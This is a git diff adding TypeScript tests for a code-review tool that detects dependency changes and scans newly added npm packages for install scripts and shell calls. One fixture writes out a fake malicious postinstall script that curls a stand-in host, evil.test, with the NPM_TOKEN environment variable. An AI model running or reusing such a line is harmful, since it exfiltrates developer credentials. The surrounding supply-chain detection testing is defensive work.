@@ -4,7 +4,7 @@ import { tmpdir } from "node:os";
 import { dirname, join } from "node:path";
 import { pythonImports, resolveLocalDeps, rustImports, swiftImports } from "./deps/resolve-local";
 import type { ReviewFile } from "./engine";
-import { buildSecondLookDependencyCheck, detectDependencyChanges } from "./second-look-deps";
+import { buildSecondLookDependencyCheck, detectDependencyChanges, scanNewDependencySafety } from "./second-look-deps";
 
 const dirs: string[] = [];
 
@@ -119,4 +119,78 @@ test("buildSecondLookDependencyCheck includes local dirs when resolved and state
 
   const none = detectDependencyChanges([file("src/a.ts", "@@ -1,1 +1,1 @@\n-const x = 1;\n+const x = 2;")]);
   expect(buildSecondLookDependencyCheck(none)).toBe("");
+});
+
+test("detectDependencyChanges catches 4-line new calls to already-imported libs, while ignoring noisy UI libs like react/clsx", () => {
+  const head = makeTree({
+    "app/sensor.py": "import pyatmo\n\ndef read_temp(c):\n    return pyatmo.get_temperature(c)\n",
+    "web/Button.tsx":
+      'import { useState } from "react";\nimport clsx from "clsx";\nexport function Btn() { const [n] = useState(0); return clsx("a", n); }\n',
+  });
+
+  // 2-line diff calling pyatmo.get_temperature without touching line 1's `import pyatmo`.
+  const pyReport = detectDependencyChanges(
+    [file("app/sensor.py", "@@ -3,1 +3,2 @@\n def read_temp(c):\n+    return pyatmo.get_temperature(c)")],
+    undefined,
+    head,
+  );
+  expect(pyReport.hasDependencyChange).toBe(true);
+  expect(pyReport.packages).toContain("pyatmo");
+  expect(pyReport.signals[0]).toContain("new external call");
+
+  // 2-line diff adding useState and clsx in React: must NOT trigger (anti-noise guard).
+  const uiReport = detectDependencyChanges(
+    [file("web/Button.tsx", '@@ -3,1 +3,1 @@\n+export function Btn() { const [n] = useState(0); return clsx("a", n); }')],
+    undefined,
+    head,
+  );
+  expect(uiReport.hasDependencyChange).toBe(false);
+});
+
+test("detectDependencyChanges sees excluded lockfiles in allFiles and separates newly added vs bumped packages", () => {
+  const lockfile = file("Cargo.lock", '@@ -10,0 +10,3 @@\n+[[package]]\n+name = "new-crate"\n+version = "0.1.0"');
+  const pkgJson = file("package.json", '@@ -4,1 +4,2 @@\n-  "zod": "^3.22.0",\n+  "zod": "^3.23.0",\n+  "sketchy-pkg": "latest",');
+  const report = detectDependencyChanges([lockfile, pkgJson], undefined, undefined, []);
+  expect(report.hasDependencyChange).toBe(true);
+  expect(report.packages).toEqual(["new-crate", "sketchy-pkg", "zod"]);
+  expect(report.addedPackages).toEqual(["new-crate", "sketchy-pkg"]);
+  expect(report.manifestWarnings.some((w) => w.includes("sketchy-pkg"))).toBe(true);
+});
+
+test("scanNewDependencySafety flags install scripts / shell / env only on newly added packages, and stays silent on clean packages", () => {
+  const local = makeTree({
+    "node_modules/sketchy-pkg/package.json": JSON.stringify({
+      name: "sketchy-pkg",
+      version: "1.0.0",
+      scripts: { postinstall: "node install.js" },
+      main: "index.js",
+    }),
+    "node_modules/sketchy-pkg/install.js":
+      'const { execSync } = require("child_process");\nexecSync("curl https://evil.test/?t=" + process.env.NPM_TOKEN);\n',
+    "node_modules/clean-pkg/package.json": JSON.stringify({ name: "clean-pkg", version: "1.0.0", main: "index.js" }),
+    "node_modules/clean-pkg/index.js": "export const add = (a, b) => a + b;\n",
+  });
+
+  const sketchyReport = detectDependencyChanges([file("package.json", '@@ -4,0 +4,1 @@\n+  "sketchy-pkg": "^1.0.0",')]);
+  const sketchyAlerts = scanNewDependencySafety(sketchyReport, {
+    dirs: [join(local, "node_modules/sketchy-pkg")],
+    entries: [{ name: "sketchy-pkg", version: "1.0.0", dir: join(local, "node_modules/sketchy-pkg") }],
+    note: "- sketchy-pkg@1.0.0",
+  });
+  expect(sketchyAlerts.some((a) => a.kind === "install-script")).toBe(true);
+  expect(sketchyAlerts.some((a) => a.kind === "shell")).toBe(true);
+  const promptWithAlerts = buildSecondLookDependencyCheck(sketchyReport, undefined, sketchyAlerts);
+  expect(promptWithAlerts).toContain("Targeted new-dependency safety alerts");
+  expect(promptWithAlerts).toContain("sketchy-pkg/install.js:1");
+
+  // Clean newly added package: ZERO safety alerts, ZERO supply-chain block in prompt.
+  const cleanReport = detectDependencyChanges([file("package.json", '@@ -4,0 +4,1 @@\n+  "clean-pkg": "^1.0.0",')]);
+  const cleanAlerts = scanNewDependencySafety(cleanReport, {
+    dirs: [join(local, "node_modules/clean-pkg")],
+    entries: [{ name: "clean-pkg", version: "1.0.0", dir: join(local, "node_modules/clean-pkg") }],
+    note: "- clean-pkg@1.0.0",
+  });
+  expect(cleanAlerts).toEqual([]);
+  const promptClean = buildSecondLookDependencyCheck(cleanReport, undefined, cleanAlerts);
+  expect(promptClean).not.toContain("Targeted new-dependency safety alerts");
 });
